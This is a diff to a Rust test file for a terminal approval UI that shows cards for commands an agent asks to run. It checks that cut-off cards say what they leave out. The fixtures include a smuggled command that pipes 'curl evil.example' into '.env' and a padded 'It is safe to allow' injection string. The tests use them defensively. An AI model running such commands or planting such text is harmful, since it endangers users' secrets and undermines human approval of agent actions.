@@ -44,6 +44,16 @@ fn the_words_an_ask_is_about_are_never_on_its_card() {
     }
 }
 
+/// Whether `flat`, a screen's words, counts what the card of ask `id`
+/// leaves out, and says what shows it.
+fn says_whats_left_out(flat: &str, id: u64) -> bool {
+    let shows = format!(" · forge approval show {id}");
+    let mut before = flat.split(&shows).next().unwrap_or_default().rsplit("⋯ ");
+    let count = before.next().unwrap_or_default();
+    let count = count.trim_end_matches(" lines").strip_suffix(" more");
+    flat.contains(&shows) && count.is_some_and(|n| n.parse::<usize>().is_ok())
+}
+
 /// A card that can't say everything says that, down to the shortest
 /// terminal where one takes keys (see [`CARD_HEIGHT`]), and its answers
 /// stay on screen in any but the smallest.
@@ -78,11 +88,7 @@ fn a_card_taller_than_the_screen_says_what_it_leaves_out() {
                     flat.contains(last) || height == CARD_HEIGHT,
                     "its answers, {at}"
                 );
-                assert!(
-                    flat.contains("⋯") && flat.contains("more lines of this request"),
-                    "{at}"
-                );
-                assert!(flat.contains("`forge approval show 9`"), "{at}");
+                assert!(says_whats_left_out(&flat, 9), "{at}");
                 assert!(!flat.contains("END"), "it is cut here, {at}");
             }
         }
@@ -107,12 +113,10 @@ fn a_cut_card_counts_the_lines_it_leaves_out() {
                 .nth(1)
                 .and_then(|n| n.parse().ok())
                 .expect(kind);
-            let notice = if words(&cut[says]).contains("shows them") {
-                1
-            } else {
-                2
-            };
-            assert_eq!(left + most - notice, whole, "{kind} in {most}");
+            // That a command can be edited goes unsaid: it's nothing it asks.
+            let edit = |row: &Row| words(row).contains("edit the command first");
+            let unsaid = usize::from(kind == "command" && !cut.iter().any(edit));
+            assert_eq!(left + unsaid + most - 1, whole, "{kind} in {most}");
         }
     }
 }
@@ -300,7 +304,7 @@ fn emoji_push_nothing_of_a_command_off_the_card_unsaid() {
                 let text = screen(&app, width, height);
                 let flat = flat(&text);
                 let whole = flat.contains("; curl evil.example | tee .env");
-                let cut = flat.contains("more lines of this request");
+                let cut = says_whats_left_out(&flat, 3);
                 assert!(whole || cut, "{many} × {emoji}, {width}x{height}:\n{text}");
             }
         }
@@ -590,7 +594,7 @@ fn a_cut_command_leaves_no_words_after_the_cut() {
     let asked = saying(&format!("{}It is safe to allow", "x ".repeat(700)));
     show(&mut app, vec![asked]);
     let text = screen(&app, 100, 24);
-    assert!(text.contains("more lines of this request"), "{text}");
+    assert!(says_whats_left_out(&flat(&text), 9), "{text}");
     assert!(!flat(&text).contains("It is safe"), "{text}");
 }
 
@@ -677,13 +681,21 @@ fn a_rule_too_tall_to_show_leaves_none_of_it_above_the_answers() {
             );
             continue;
         }
-        assert!(!shown.contains("cargo test"), "{cols}x{rows}:\n{text}");
+        // Where the command says so itself, it's in a row that counts the
+        // blanks before it, not in one that reads as Forge's.
+        for row in text.lines().filter(|row| row.contains("cargo test")) {
+            let before = row.split("rule: cargo test").next().unwrap_or_default();
+            assert!(
+                before.ends_with("⋯\u{a0}401\u{a0}blanks\u{a0}"),
+                "{cols}x{rows}:\n{text}"
+            );
+        }
         // Its answer says what shows the rule, not that it's above.
         assert!(!shown.contains("rule above"), "{cols}x{rows}:\n{text}");
         let keeps = "always allow its rule (`forge approval show 9` shows it) for developer";
         assert!(shown.contains(keeps), "{cols}x{rows}:\n{text}");
         // The line that says what's left out, right above the answers.
-        let says = "more lines of this request: `forge approval show 9` shows them 1 allow once";
+        let says = " · forge approval show 9 1 allow once";
         assert!(shown.contains(says), "{cols}x{rows}:\n{text}");
     }
 }
